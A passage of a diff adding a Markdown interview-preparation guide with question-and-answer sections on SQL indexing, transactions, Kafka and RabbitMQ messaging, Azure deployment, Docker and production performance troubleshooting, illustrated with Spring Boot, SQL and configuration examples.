+    ON award (client_id, status, award_date DESC);
+```
+
+**Column order matters.** Equality columns come first, then the range or sort column. This index also helps a search by `client_id` alone, but not a search by `status` alone.
+
+If the index contains every column the query needs, the database does not visit the table at all. That is a **covering index**.
+
+Indexes are not free. Every insert and update must maintain them, so I avoid indexing columns with few distinct values, very small tables, and columns nobody filters by. I also check foreign key columns. In Oracle, a missing index there can cause locking when the parent row is deleted or its key is changed.
+
+? What is the difference between clustered and non-clustered indexes? Where did you use them?
+
+A **clustered index is the table itself**, stored in the order of the key. A **non-clustered index is a separate structure** that holds the key and a pointer to the row.
+
+| Point | Clustered | Non-clustered |
+| How many per table | One | Many (up to 999 in SQL Server) |
+| Leaf level holds | The full row | The key, a pointer and any included columns |
+| Best for | Ranges, primary key | Selective searches |
+| Extra step | None | A lookup for columns not in the index |
+| Book example | A dictionary | The index at the back |
+
+In SQL Server, a primary key becomes the clustered index by default. A good clustered key is narrow, unique and always increasing. A random GUID is a poor choice because new rows land in the middle and split pages.
+
+**In Oracle, which I have used most, it is different.** Tables are normally unordered heaps, and all ordinary indexes are like non-clustered ones. The nearest thing to a clustered index is an **index-organized table**. In MySQL InnoDB, the primary key is always the clustered index.
+
+? Explain a deadlock issue you encountered and how you resolved it.
+
+A deadlock is when two transactions each hold something the other needs, so neither can continue. The database notices, picks one as the victim and cancels it.
+
+![Two transactions locking the same rows in opposite order](img/pa-13.jpg)
+
+A realistic case in my domain is a scheduled dividend job and an admin's award release updating the same two participants in a different order.
+
+How I would resolve it:
+1. Get the deadlock graph in SQL Server, or the trace file named in the alert log after an `ORA-00060` error in Oracle. It shows both statements.
+2. Make every process lock rows **in the same order**, for example sorted by participant ID. This is the real fix.
+3. Make transactions shorter. No remote call or file work inside one.
+4. Add a missing index if a scan is locking more rows than needed.
+5. Retry the victim two or three times, because a deadlock is safe to retry.
+
+? How did you handle database transactions in your project?
+
+In Spring I use **declarative transactions** with `@Transactional` on the service method, because the service knows where the business operation starts and ends.
+
+```java
+@Transactional(rollbackFor = Exception.class, timeout = 30)
+public void processDividend(Long dividendId) {
+    Dividend dividend = dividendRepo.findById(dividendId).orElseThrow();
+    for (Holding h : holdingRepo.findEligible(dividend.getRecordDate())) {
+        paymentRepo.save(DividendPayment.of(dividend, h));
+    }
+    dividend.markProcessed();
+}
+```
+
+The habits I follow, and check for in code reviews:
+- Keep it short. No REST call or file generation inside a transaction.
+- Use `readOnly = true` for queries.
+- Commit big jobs in **chunks**, for example 1,000 rows, so one bad row does not undo two hours of work.
+- Publish messages only after the commit.
+
+| Propagation | Meaning | Example |
+| `REQUIRED` (default) | Join the current one or start one | Normal service methods |
+| `REQUIRES_NEW` | Always a separate transaction | An audit entry that must survive a rollback |
+| `MANDATORY` | Fail if there is none | A helper that must never run alone |
+
+? Explain different transaction isolation levels and where you used them.
+
+Isolation decides **what one transaction can see of another**. A higher level is safer but allows less concurrency.
+
+| Level | Dirty read | Non-repeatable read | Phantom read |
+| Read uncommitted | Possible | Possible | Possible |
+| Read committed | No | Possible | Possible |
+| Repeatable read | No | No | Possible |
+| Serializable | No | No | No |
+
+In simple words: a **dirty read** sees data that was never committed. A **non-repeatable read** gets a different value when it reads the same row again. A **phantom** is a new row that appears when the same search is repeated.
+- **Read committed** is the default in both Oracle and SQL Server, and I use it for almost everything.
+- **Snapshot or serializable** suits a financial report that must show one consistent moment, such as totals and details that have to match.
+
+For updating a share balance I usually do not raise the isolation level. I use optimistic locking on that one row, which is cheaper.
+
+**Good to know:** Oracle supports only read committed and serializable, plus a read-only mode, and it never allows dirty reads. Readers do not block writers there. SQL Server behaves in a similar way when read committed snapshot is turned on.
+
+? How did you implement pagination for large datasets?
+
+I use two methods, and the choice depends on how deep the user goes.
+
+| Point | Offset pagination | Keyset pagination |
+| How | Skip N rows, take the next 50 | "Give me 50 rows after this ID" |
+| Speed on page 1 | Fast | Fast |
+| Speed on page 10,000 | Slow, it still reads all skipped rows | Same as page 1 |
+| Jump to page 37 | Yes | No, only next and previous |
+| New rows arriving | Rows may repeat or be missed | Stable |
+| Good for | Admin tables | Exports, endless scroll, large data |
+
+```sql
+-- keyset: the index finds the starting point directly
+SELECT award_id, award_date, shares
+FROM   award
+WHERE  client_id = :client
+  AND  award_id  > :last_seen_id
+ORDER  BY award_id
+FETCH FIRST 50 ROWS ONLY;
+```
+
+In Spring Data, `Pageable` gives offset pagination. A `Page` also runs a count query, which can be slower than the data query itself. If the screen does not need the total, I return a `Slice`.
+
+I always set a **maximum page size** on the server and sort by a unique column, otherwise rows can move between pages.
+
+? How did you handle millions of records without affecting application performance?
+
+The main idea is to **never let user traffic and heavy data work compete**, and to never load everything into memory.
+
+| Technique | What it does |
+| Right indexes | Reads only the rows that are needed |
+| Pagination | Limits what one request can ask for |
+| Partitioning by date | A query for this year ignores older data |
+| Batch processing | Works in chunks of, say, 1,000 rows |
+| Streaming | Writes an export row by row, not from a huge list |
+| Summary tables | Totals are prepared in advance |
+| Read replica | Reports do not slow the main database |
+| Archiving | Moves old, closed records out of the way |
+
+For scheduled reports and data exports, the pattern I trust is: read with a cursor in chunks, write each chunk to the file, clear the persistence context, continue. Memory stays flat whether there are ten thousand rows or ten million.
+
+**Spring Batch** gives this out of the box, including restarting from the last finished chunk after a failure.
+
+? Explain how you used Entity Framework Core versus Dapper. Why did you choose one over the other?
+
+Both are .NET data access tools. In Java, the same choice is **Hibernate/JPA compared with JdbcTemplate or MyBatis**.
+
+| Point | EF Core (like Hibernate/JPA) | Dapper (like JdbcTemplate or MyBatis) |
+| Type | Full ORM | Thin mapper, you write the SQL |
+| Change tracking | Yes | No |
+| Migrations | Built in | None |
+| Speed | Good, with some overhead | Very close to raw SQL |
+| Risk | Hidden slow queries, N+1 | More SQL to maintain by hand |
+| Best for | Saving business objects | Reports and heavy reads |
+
+I would **use both**. For creating a grant or releasing an award, the ORM is ideal, because it handles relationships, optimistic locking and transactions. For a tax report joining eight tables, I write the SQL myself and map the result to a simple object.
+
+This also matches the CQRS idea: ORM for commands, plain SQL for queries.
+
+To be fair to EF Core, `AsNoTracking()` and projections close much of the speed gap, so I would measure before adding a second tool.
+
+? How did you identify and resolve the N+1 query problem?
+
+N+1 means one query loads a list, and then **one more query runs for every item in it**. For 500 participants with their grants, that is 501 queries. Each is fast, but together they take seconds.
+
+**How I find it:** I turn on SQL logging or Hibernate statistics and see the same query repeated with different IDs. It often stays hidden in development, because there are only five test rows.
+
+```java
+// 1 query for participants, then 1 more for each participant
+participants.forEach(p -> total += p.getGrants().size());
+
+// fixed: one query
+@Query("select distinct p from Participant p left join fetch p.grants where p.clientId = :id")
+List<Participant> findWithGrants(@Param("id") Long id);
+```
+
+| Fix | When |
+| `join fetch` or `@EntityGraph` | I need the children, and there is one collection |
+| `@BatchSize` | Several collections, loads them in groups |
+| DTO projection | I only need a few columns. This is usually the best for lists |
+
+Two cautions. Changing everything to EAGER is not a fix, it only moves the problem. And `join fetch` on a collection together with pagination makes Hibernate page **in memory**, which is dangerous on large tables.
+
+In EF Core, the same fixes are `Include()`, `AsSplitQuery()` and `Select()`.
+
+? How did you implement database migration across development, QA, staging, and production?
+
+Every change is a numbered script in Git, and **the same script runs in every environment in the same order**. In Java I use Flyway or Liquibase. In .NET it would be EF Core migrations.
+
+![The same scripts move through each environment](img/pa-14.jpg)
+
+1. The developer adds `V42__add_dividend_status.sql` in the same pull request as the code.
+2. The pipeline runs it on an empty database, to prove that a full build works.
+3. QA and staging get it automatically. Staging has production-like volume, so I can see how long it takes.
+4. In production it runs as a **separate, approved step** before the new code starts.
+
+The rules are: never edit a script that has already run, never change production by hand, and take a backup or restore point before risky changes.
+
+The application's normal database user should not have the right to change tables. Migrations use a separate account.
+
+? Explain how you handled optimistic and pessimistic concurrency.
+
+Both protect against the **lost update**: two people open the same record, both save, and the first change disappears.
+
+| Point | Optimistic | Pessimistic |
+| Idea | Assume conflicts are rare, check when saving | Lock the row before changing it |
+| How | A version column | `SELECT ... FOR UPDATE` |
+| On conflict | The second save fails | The second user waits |
+| Good for | Screens, most updates | Short, busy, critical updates |
+| Risk | The user must retry | Waiting and deadlocks |
+
+```java
+@Entity
+public class ShareBalance {
+    @Id private Long participantId;
+    private BigDecimal shares;
+    @Version private long version;     // checked and increased on every update
+}
+
+public interface ShareBalanceRepository extends JpaRepository<ShareBalance, Long> {
+    @Lock(LockModeType.PESSIMISTIC_WRITE)
+    @Query("select b from ShareBalance b where b.participantId = :id")
+    Optional<ShareBalance> findForUpdate(@Param("id") Long id);
+}
+```
+
+With `@Version`, if someone else saved first, the update matches zero rows and Spring throws an optimistic locking exception. I turn that into a **409 Conflict** with the message "this record was changed, please reload".
+
+My default is optimistic. I would use pessimistic locking when many processes update the same row, such as a share pool being allocated.
+
+? How did you implement soft deletion and auditing?
+
+**Soft delete** marks a row as deleted instead of removing it. In a financial system we rarely remove anything, because someone may ask about it years later.
+
+```java
+@Entity
+@SQLDelete(sql = "update grant_award set deleted = 1 where id = ?")
+@SQLRestriction("deleted = 0")
+@EntityListeners(AuditingEntityListener.class)
+public class GrantAward {
+    @Id private Long id;
+    private boolean deleted;
+    @CreatedBy        private String createdBy;
+    @CreatedDate      private Instant createdAt;
+    @LastModifiedBy   private String modifiedBy;
+    @LastModifiedDate private Instant modifiedAt;
+}
+```
+
+Spring Data fills the audit fields automatically once `@EnableJpaAuditing` is on and an `AuditorAware` bean returns the logged-in user.
+
+Those columns only show the **last** change. When the business needs the full history with old and new values, I use a history table, either through **Hibernate Envers** or database triggers.
+
+Watch out for unique constraints. If a deleted row still holds the email address, the same person cannot be added again, so the constraint must apply only to active rows.
+
+? How did you design database tables for a complex business transaction?
+
+I start from the business events, not from the screens. For award release I ask: what happens, what must never be lost, and what will an auditor ask?
+
+![A simplified design for grants, vesting and awards](img/pa-15.jpg)
+
+The rules I apply:
+1. **Normalise first** to third normal form, so each fact is stored once.
+2. **Header and lines.** One grant, many vesting events.
+3. **Store what was true at that time.** The price and tax rate used are saved on the transaction. If the rate changes next year, last year's record must not change.
+4. **Correct types.** `NUMBER(19,4)` or `BigDecimal` for money and shares, never floating point.
+5. **Let the database protect the data.** Primary keys, foreign keys, unique and check constraints.
+6. **Never overwrite history.** A correction is a new reversing row.
+
+I then write the five most important queries against the design before anything is built. If one of them needs nine joins, I reconsider.
+
+@5
+
+? Where and why did you use Kafka or RabbitMQ in your project?
+
+I choose between them by asking whether I need a **stream of events** or a **queue of tasks**.
+
+| Point | Kafka | RabbitMQ |
+| Model | A log. Messages stay after being read | A queue. Messages leave once confirmed |
+| Read again later | Yes, go back to an older offset | Not with a normal queue |
+| Order | Within a partition | Within a queue with one consumer |
+| Routing | Simple, by topic | Very flexible, with exchanges |
+| Volume | Very high | High |
+| Best for | Events for many consumers, audit, analytics | Background jobs, retries, task distribution |
+
+In the equity domain I would use them like this:
+- **Kafka** for `AwardReleased` or `GrantVested`. Tax, notification and reporting each read it independently, and a new consumer can read old events.
+- **RabbitMQ** for "generate this report" jobs. One worker takes one job, and a failed job goes to a retry queue.
+
+The reason for a broker at all is **decoupling**. The user's request finishes quickly, and a slow or stopped consumer does not break it.
+
+? Explain the difference between synchronous and asynchronous communication in microservices.
+
+Synchronous is like a **phone call**: both sides must be available, and I wait for the answer. Asynchronous is like an **email**: I send it and carry on.
+
+| Point | Synchronous | Asynchronous |
+| Examples | REST, gRPC | Kafka, RabbitMQ |
+| Caller waits | Yes | No |
+| Other service is down | The call fails | The message waits |
+| Consistency | Immediate | Eventual |
+| Finding a problem | Easier | Harder, needs tracing |
+| Sudden peak | Hits every service | The queue absorbs it |
+
+My rule: **queries are synchronous, and side effects are asynchronous**. When a participant opens the portal, they need the balance now, so that is REST. When an award is released, the confirmation email and the reporting update can happen a few seconds later, so those are events.
+
+The trap to avoid is a **long synchronous chain**. If A calls B, B calls C and C calls D, and each is available 99.9% of the time, the whole chain is only about 99.6%. The delays add up too.
+
+? How did you implement event-driven architecture?
+
+In event-driven design, a service announces **something that has happened**, in the past tense, and does not know or care who listens.
+
+![One event, several independent consumers](img/pa-16.jpg)
+
+How I build it with Spring Boot and Kafka:
+1. Agree on the event names and content with the business: `GrantCreated`, `GrantVested`, `AwardReleased`.
+2. Use a common envelope: event ID, type, version, time, trace ID.
+3. The producer saves its data and the event together, using the outbox pattern.
+4. Each consumer has its own consumer group and handles duplicates.
+5. Failed messages go to a dead letter topic with an alert.
+
+I choose the message key carefully. With the participant ID as the key, all events for one participant stay in order.
+
+I also decide how much data an event carries. A thin event has only an ID, so consumers call back for details. A fuller event avoids that call but shares more data. For sensitive equity data I lean towards **thin events**.
+
+? How did you handle failed messages?
+
+First I decide **what kind of failure it is**, because the correct action is the opposite in each case.
+
+| Type | Example | Action |
+| Temporary | Database timeout, service down | Retry with a growing delay |
+| Permanent | Invalid data, unknown participant | No retry, straight to the dead letter queue |
+| Bug in our code | Null pointer on an unusual record | Dead letter queue, fix, then replay |
+
+![How a failed message is handled](img/pa-17.jpg)
+
+The two things I would never do are **swallow the exception**, which loses the message silently, and **retry forever**, which blocks every message behind it.
+
+Every failed message is stored with the error, the original topic and the time. Then someone is alerted. Without an alert, a dead letter queue is only a quiet place to lose data.
+
+? Explain Dead Letter Queues. Where did you use them?
+
+A dead letter queue is a **separate queue for messages that could not be processed** after all attempts. It has two purposes: the bad message stops blocking the good ones, and nothing is lost.
+
+| In RabbitMQ | In Kafka |
+| Built in. Set `x-dead-letter-exchange` on the queue | Not built into the broker. The consumer publishes to a topic such as `awards.DLT` |
+| A rejected or expired message is moved by the broker | Spring Kafka does it with `DeadLetterPublishingRecoverer` |
+
+What I consider a complete setup:
+1. The message is stored with its error reason and original headers.
+2. An alert fires as soon as the queue is not empty.
+3. There is a simple tool or endpoint to **replay** messages after the fix.
+4. Consumers are idempotent, so a replay is safe.
+5. Someone owns the queue and checks it.
+
+In the equity domain I would use it for award and tax events. A tax record that quietly disappears is far worse than one that is late.
+
+? How did you implement retry policies for message processing?
+
+A good policy has **a limit, a growing delay and some randomness**. The randomness, called jitter, stops all consumers from retrying at the same moment and knocking the service down again.
+
+```java
+@RetryableTopic(
+    attempts = "4",                                      // 1 try + 3 retries
+    backoff = @Backoff(delay = 2000, multiplier = 3, random = true),
+    exclude = ValidationException.class)                 // never retry bad data
+@KafkaListener(topics = "award-released", groupId = "tax-service")
+public void handle(AwardReleased event) {
+    taxService.recordWithholding(event);
+}
+
+@DltHandler
+public void failed(AwardReleased event) {
+    failedEventService.storeAndAlert(event);
+}
+```
+
+With `@RetryableTopic`, Spring Kafka moves the failed message to a **separate retry topic**, so the main topic continues.
+
+| Attempt | Roughly when |
+| 1 | Immediately |
+| 2 | About 2 seconds later |
+| 3 | About 6 seconds after that |
+| 4 | About 18 seconds after that |
+| Then | Dead letter topic and an alert |
+
+The trade-off is ordering. While one message waits in a retry topic, later messages for the same participant can overtake it. If order matters, I use a blocking retry with a short limit instead.
+
+? How did you ensure messages were processed in the correct order?
+
+I first ask **order of what?** Global order is expensive and almost never needed. Usually only events for the same entity must be in order, such as all the events of one grant.
+
+**In Kafka**, order is guaranteed inside a partition, and messages with the same key go to the same partition:
+
+```java
+kafkaTemplate.send("grant-events", grantId.toString(), event);  // the key decides the partition
+```
+
+![Same key, same partition, same order](img/pa-18.jpg)
+
+On the consumer side, one partition is read by one consumer in the group, so the order is kept as long as I do not hand messages to a thread pool.
+
+**In RabbitMQ**, I use one queue with one active consumer, or a consistent hash exchange to split by key.
+
+Things that break the order: a non-blocking retry topic, adding partitions later (keys move), and a producer without idempotence enabled.
+
+As a safety net, the event carries a **sequence or version number**. If the consumer has already applied version 6, it ignores version 5.
+
+? What is the Outbox Pattern? Did you implement it?
+
+It solves the **dual write problem**. I need to save to the database and publish an event. These are two systems, and a crash between them leaves one done and the other not.
+
+With the outbox, I write the event into an `outbox` table **in the same transaction** as the business data. A separate process then reads the table and publishes.
+
+![The outbox pattern](img/pa-19.jpg)
+
+```java
+@Transactional
+public void releaseAward(Long awardId) {
+    Award award = awardRepo.findById(awardId).orElseThrow();
+    award.markReleased();
+    outboxRepo.save(OutboxEvent.of("AwardReleased", award.getId()));   // same commit
+}
+```
+
+| Publisher | Good | Bad |
+| Polling job | Simple | A small delay, extra queries |
+| Change data capture (Debezium) | Near real time, no polling | More infrastructure |
+
+The outbox gives at-least-once delivery. The publisher may crash after sending and before marking the row, so the event can go out twice. That is why **outbox and idempotent consumer always go together**.
+
+? How did you handle duplicate events?
+
+I accept that duplicates will happen and make them **harmless**. Question 19 shows the consumer code. Here I would explain where duplicates come from and what I do about each.
+
+| Source | Protection |
+| The producer retries after a timeout | Kafka idempotent producer (`enable.idempotence=true`) |
+| The consumer crashes before saving its offset | Processed event table |
+| The outbox publisher sends twice | Same event ID, so the consumer recognises it |
+| Someone replays a dead letter | Processed event table |
+| The user clicks twice | Idempotency key in the API |
+
+Where I can, I make the operation **naturally idempotent**. "Set the status to RELEASED" is safe to repeat. "Add 100 shares" is not, so I store it as a transaction with a unique reference and calculate the balance from those rows.
+
+If asked about "exactly once": Kafka supports it for reading from Kafka and writing back to Kafka. As soon as my own database or an external API is involved, I still need idempotency.
+
+? How did you monitor message queues and identify processing bottlenecks?
+
+The number I watch first is **consumer lag**: how many messages are waiting. One value means little. The trend tells the story.
+
+| Signal | What it tells me |
+| Lag is growing | Consumers are slower than producers |
+| Lag on one partition only | A hot key, or one stuck message |
+| Age of the oldest message | What the business really feels |
+| Processing time per message | Whether our own code is slow |
+| Dead letter count | Data or code problems |
+| Frequent rebalances | Consumers are being thrown out of the group |
+
+**Tools:** Kafka metrics in Prometheus and Grafana, the `kafka-consumer-groups` command, or the RabbitMQ management screen.
+
+**To fix a bottleneck** I first find where the time goes. Usually it is a slow query or a remote call in the consumer, not Kafka. Then I process in batches, add an index, and only after that add consumers. In Kafka, more consumers than partitions gives nothing, because the extra ones sit idle.
+
+If one message takes longer than `max.poll.interval.ms`, the consumer is removed from the group and the message is delivered again. That looks like a random duplicate, but it is really a slow consumer.
+
+@6
+
+? Explain your application deployment architecture in Azure.
+
+This is a typical layout. If your experience is on **AWS**, say so first, and then show that you know the matching Azure services.
+
+![A typical Azure layout for this kind of system](img/pa-20.jpg)
+
+A request passes the front door and firewall, reaches the gateway, and is sent to a service running in AKS. Services use Azure SQL and Redis over private connections, send messages through Service Bus, and read secrets from Key Vault with a managed identity. Only the front door is public.
+
+| Purpose | Azure | AWS |
+| Containers | AKS, Container Apps | EKS, ECS |
+| Simple web hosting | App Service | Elastic Beanstalk |
+| Database | Azure SQL | RDS |
+| Files | Blob Storage | S3 |
+| Messaging | Service Bus, Event Hubs | SQS/SNS, MSK, Kinesis |
+| Secrets | Key Vault | Secrets Manager |
+| Monitoring | Azure Monitor, Application Insights | CloudWatch, X-Ray |
+| Identity | Entra ID, managed identity | IAM roles |
+
+? Which Azure services did you use, and what was the responsibility of each?
+
+Name the services you have really used, and show that you know the equivalents on the other cloud.
+
+| Azure service | Responsibility | AWS equivalent |
+| App Service or AKS | Runs the application | Elastic Beanstalk or EKS |
+| Azure Container Registry | Stores Docker images | ECR |
+| Azure SQL Database | Relational data | RDS |
+| Azure Cache for Redis, Azure Managed Redis | Caching | ElastiCache |
+| Service Bus | Queues and topics | SQS and SNS |
+| Blob Storage | Reports and exports | S3 |
+| Key Vault | Secrets and keys | Secrets Manager, KMS |
+| Entra ID | Identity | IAM Identity Center, Cognito |
+| Application Insights | Performance and errors | CloudWatch, X-Ray |
+| Azure DevOps | Repositories and pipelines | CodePipeline, or GitHub Actions on either |
+
+For our type of work, the storage service matters more than people expect. A generated tax report should not live on a server's disk. It goes to Blob Storage or S3, encrypted, with a short-lived link for the download.
+
+? How did you deploy microservices using Azure Kubernetes Service or Azure App Service?
+
+I would choose the platform by the number of services and the skills of the team.
+
+| Point | App Service | AKS |
+| Effort | Low, the platform is managed | High, needs Kubernetes skills |
+| Good for | A few web apps or APIs | Many services |
+| Release | Deployment slots with a swap | Rolling update |
+| Scaling | Rules on the plan | Pods and nodes separately |
+
+**The steps for AKS:** build the image, push it to the container registry, then apply the deployment. A minimal version looks like this:
+
+```yaml
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: tax-service
+spec:
+  replicas: 3
+  selector:
+    matchLabels: { app: tax-service }
+  template:
+    metadata:
+      labels: { app: tax-service }
+    spec:
+      containers:
+        - name: tax-service
+          image: myregistry.azurecr.io/tax-service:2.4.1
+          ports: [{ containerPort: 8080 }]
+          readinessProbe:
+            httpGet: { path: /actuator/health/readiness, port: 8080 }
+          resources:
+            requests: { cpu: 250m, memory: 512Mi }
+            limits:   { memory: 1Gi }
+```
+
+**For App Service:** deploy to a staging slot, let it warm up, test it, then swap it with production. If something is wrong, swap back.
+
+For three services I would pick App Service or Container Apps. Kubernetes for three services is more platform than product.
+
+? Explain your CI/CD pipeline from code commit to production deployment.
+
+With **Jenkins or GitHub Actions**, Maven and Docker, the pipeline I aim for looks like this:
+
+![From commit to production](img/pa-21.jpg)
+
+| Stage | What happens | It stops if |
+| Commit | Pull request and code review | Not approved |
+| Build | Maven compiles the code | It does not compile |
+| Test | JUnit and Mockito, then integration tests | Any test fails |
+| Quality and security | Static analysis, dependency scan | Serious issue found |
+| Package | Docker image tagged with the version | The build fails |
+| QA and staging | Automatic deployment, regression tests | Tests fail |
+| Production | Manual approval, then deployment | Not approved |
+| After release | Smoke test, watch the metrics | Errors rise, so roll back |
+
+The principle is **build once and promote the same image**. If I rebuilt it for production, I would be releasing something nobody tested.
+
+As technical lead, I coordinated release planning and deployment readiness across teams. A good pipeline makes that a checklist and not a stressful evening.
+
+? How did you manage environment-specific configurations in Azure?
+
+The method is the same on any cloud: one build, with the settings coming from outside.
+
+| Where | What I keep there |
+| App Service application settings | Simple values for each app, passed as environment variables |
+| Slot settings | Values that must stay with staging and not move in a swap |
+| Azure App Configuration | Settings shared by many services, and feature flags |
+| Key Vault | Passwords, keys, certificates |
+| ConfigMap in AKS | Values for each namespace |
+
+In Spring Boot, an environment variable overrides the value in `application.yml`. So `SPRING_DATASOURCE_URL` replaces `spring.datasource.url` with no code change, and `SPRING_PROFILES_ACTIVE=prod` selects the profile.
+
+I keep the **infrastructure itself in code** too, with Terraform or Bicep. Each environment then has a small file of its own values, and the difference between staging and production is visible in Git.
+
+The mistake I look for in review is `if (env.equals("prod"))` in the code. That means production runs a path that was never tested.
+
+? How did you use Azure Key Vault to secure secrets?
+
+The goal is that **no secret exists in code, in Git or in a developer's file**. Key Vault stores it, and the application gets it at runtime using its own identity.
+
+![Reading a secret without storing any password](img/pa-22.jpg)
+
+1. Create a separate vault for each environment.
+2. Give the application a **managed identity**, so it has no password for the vault itself.
+3. Give that identity the right to read secrets only, nothing more.
+4. The application loads the secret at startup.
+5. Change secrets regularly, and turn on access logs.
+
+In Spring Boot, the Azure starter exposes vault secrets as normal properties, so the code still reads `spring.datasource.password`. On AWS I would do the same with Secrets Manager and an IAM role.
+
+If a secret ever reaches Git, removing the commit is not enough, because the history and other people's copies still have it. The only fix is to **change the secret immediately**.
+
+? How did you monitor application performance using Azure Application Insights?
+
+Application Insights is Azure's application monitoring tool. It collects requests, database calls, exceptions and traces, and joins them into one view. The current approach is based on **OpenTelemetry**, the open standard.
+
+For a Spring Boot service there is no code change. I attach the agent and set the connection string:
+
+```bash
+export APPLICATIONINSIGHTS_CONNECTION_STRING="<from Key Vault>"
+java -javaagent:applicationinsights-agent.jar -jar tax-service.jar
+```
+
+| View | The question it answers |
+| Application map | Which service or database is slow? |
+| Performance | Which endpoint is slow, and in which step? |
+| Failures | What is failing, and since when? |
+| Live metrics | How is the release going right now? |
+
+```text
+requests
+| where timestamp > ago(1h)
+| summarize count(), percentile(duration, 95) by name
+| order by percentile_duration_95 desc
+```
+
+I look at the **95th percentile, not the average**. An average of 200 ms can hide that one user in twenty waits five seconds.
+
+On AWS, I would use CloudWatch with X-Ray or OpenTelemetry for the same job.
+
+? How did you troubleshoot an application that worked locally but failed in production?
+
+If it works on my machine and fails in production, then **something is different**, so I list the differences and do not guess.
+
+| Difference | Typical example | How I check |
+| Configuration | Missing environment variable | Startup log, compare settings |
+| Data | A null or a volume we never tested | Try it with a masked copy |
+| Network | Firewall, DNS, expired certificate | `curl` from inside the container |
+| Permissions | Database user or file access | The exact error in the log |
+| Versions | A different Java or library version | Image tag, `mvn dependency:tree` |
+| Environment | Linux is case-sensitive, the time zone is UTC | Run the same image locally |
+| Load | Connection pool is exhausted | Metrics at the time of failure |
+
+My order of work:
+1. Read the **first** error in the log, not the last one.
+2. Ask what changed: a release, configuration, data or a certificate.
+3. Run the same Docker image locally with production-like settings.
+4. Fix it, and add a check so it cannot happen silently again.
+
+Time zones deserve a mention. A vesting date calculated in UTC can move to the previous day in a time zone behind UTC. That kind of bug never shows on a laptop where everything is in one zone.
+
+? How did you implement containerization using Docker?
+
+Docker packs the application with its exact runtime, so it behaves the same everywhere. For Spring Boot I use a **multi-stage build**: the first stage compiles, and the second contains only what is needed to run.
+
+```dockerfile
+FROM maven:3.9-eclipse-temurin-21 AS build
+WORKDIR /src
+COPY pom.xml .
+RUN mvn -q dependency:go-offline
+COPY src ./src
+RUN mvn -q package -DskipTests
+
+FROM eclipse-temurin:21-jre
+RUN useradd --system app
+USER app
+COPY --from=build /src/target/*.jar /app.jar
+ENV JAVA_TOOL_OPTIONS="-XX:MaxRAMPercentage=75"
+EXPOSE 8080
+ENTRYPOINT ["java", "-jar", "/app.jar"]
+```
+
+| Choice | Reason |
+| Copy `pom.xml` first | Dependencies stay cached, so builds are faster |
+| JRE and not JDK in the final image | Smaller, less to attack |
+| `USER app` | Does not run as root |
+| `MaxRAMPercentage` | Java respects the container's memory limit |
+| Tests skipped here | They already ran in the pipeline |
+
+For local work I use Docker Compose to start the service, the database and Redis with one command, so a new developer is ready on the first day. Images are scanned for known vulnerabilities, and no secret is ever placed in one.
+
+? Explain how you handled scaling when application traffic suddenly increased.
+
+There is an immediate answer and a permanent one.
+
+**Right now:**
+1. Add instances. This is quick when the services are stateless.
+2. Protect the core. Limit the request rate and pause heavy background jobs such as exports.
+3. Check the database before adding more instances. If it is the bottleneck, more application servers make it **worse**.
+
+**For next time:**
+
+| Layer | What I put in place |
+| Application | Automatic scaling on CPU, or better, on requests or queue length |
+| Database | Read replica, correct pool size, indexes |
+| Reads | Redis cache, CDN for static files |
+| Writes | Put the work on a queue, process it at a steady pace |
+| Testing | Load test at two or three times the expected peak |
+
+A common mistake is the connection pool. Twenty instances with 50 connections each need 1,000 database connections, which can exceed what the database allows.
+
+In equity compensation, many peaks are **predictable**: vesting dates, dividend dates and tax season. So I would scale up before the date and not wait for an alarm.
+
+@7
+
+? Describe a major production performance issue you faced and how you identified its root cause.
+
+The work I can speak about is **scheduled reports and data exports** on the equity platform. They were slow, and we made them clearly faster. I would tell it in this order, with real numbers.
+
+![How I narrow down a performance problem](img/pa-23.jpg)
+
+1. **Problem.** Report and export jobs took too long, which delayed the operations team.
+2. **Measure.** I split the job into parts: reading data, calculating, writing the file. Guessing would have wasted time.
+3. **Find the cause.** In jobs like this, most of the time usually goes to data access: repeated queries, too many columns, or everything loaded in memory.
+4. **Fix.** One efficient query in place of many, processing in chunks, and only the needed columns.
+5. **Prove it.** Compare the same report and the same data before and after, and check that the figures are identical.
+6. **Prevent it.** Record the job duration and alert when it grows.
+
+The last check matters. A faster tax report with a wrong figure is not an improvement.
+
+? How did you improve API response time from several seconds to milliseconds?
+
+I would not promise milliseconds by magic. I find where the seconds go, then remove the biggest part first. An example of what a slow call can look like:
+
+| Part | Example before | Fix | Example after |
+| Database, N+1 queries | 2,400 ms | One query with a projection | 60 ms |
+| Remote calls, one after another | 900 ms | Run them in parallel | 300 ms |
+| Creating a very large JSON | 400 ms | Pagination, fewer fields | 30 ms |
+| Same reference data each time | 200 ms | Redis cache | 5 ms |
+| Total | 3,900 ms |  | 395 ms |
+
+The order I follow:
+1. **Measure** with a trace, not by intuition.
+2. **Database first.** This is where I usually find the most.
+3. **Do less.** Return less data and call fewer services.
+4. **Do it in parallel** when the calls do not depend on each other.
+5. **Cache** what rarely changes.
+6. **Move slow work out.** An export returns "accepted" at once and notifies the user when it is ready.
+
+Caching comes late on purpose. If I cache a bad query, it is still bad for the first user and every time the cache expires.
+
+? How did you identify memory leaks in your .NET application?
+
+This is the answer for Java, with the .NET tools next to it. The method is the same.
+
+**The sign:** memory after each garbage collection keeps rising. A normal application goes up and down like a saw. A leak is a saw that climbs.
+
+| Step | Java | .NET |
+| Watch the memory | Actuator, GC logs, VisualVM | `dotnet-counters` |
+| Take a dump | `jcmd <pid> GC.heap_dump app.hprof` | `dotnet-gcdump`, `dotnet-dump` |
+| Analyse it | Eclipse MAT, dominator tree | Visual Studio, PerfView |
+1. Take one dump, let the application work, then take a second.
+2. Compare which class has grown.
+3. Follow the **path to the GC root** to see who is still holding the objects.
+
+| Usual cause | Fix |
+| Static map used as a cache | A real cache with a size limit and expiry |
+| `ThreadLocal` never cleared | `remove()` in a `finally` block |
+| Streams or connections not closed | try-with-resources (`using` in .NET) |
+| Listeners never removed | Unregister them |
+| Huge Hibernate session in a batch | `flush()` and `clear()` after each chunk |
+
+In production I always set `-XX:+HeapDumpOnOutOfMemoryError`, so the evidence is saved when it happens at night. A heap dump contains real customer data, so I treat the file as confidential.
+
+? How did you handle high CPU utilization in a production application?
+
+First I keep the service alive, then I find **which thread** is using the CPU.
+
+```bash
+top -H -p <pid>                    # the busiest thread, for example 12345
+printf '%x\n' 12345                # convert the ID to hex: 3039
+jcmd <pid> Thread.print > t1.txt   # find nid=0x3039, or the decimal ID in newer Java
+```
+
+I take three thread dumps about ten seconds apart. If the same method is on top in all three, that is the cause.
+
